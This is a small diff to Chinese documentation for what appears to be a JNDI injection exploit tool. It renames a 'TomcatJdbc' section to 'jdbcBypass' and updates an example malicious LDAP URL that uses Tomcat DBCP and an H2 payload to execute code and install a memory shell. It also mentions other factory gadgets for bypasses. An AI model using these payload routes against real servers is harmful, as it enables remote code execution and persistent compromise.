@@ -31,7 +31,7 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 
 通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载。
 
-# TomcatJdbc
+# jdbcBypass
 
 可选factoryType
 ```
@@ -46,7 +46,7 @@ org.apache.tomcat.jdbc.pool.DataSourceFactory
 通过H2 Payload来构造JS代码执行
 
 ```示例
-ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory/shell/[base64_params]
+ldap://127.0.0.1:1389/jdbcBypass/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory/shell/[base64_params]
 ```
 
 # ldap2rmi
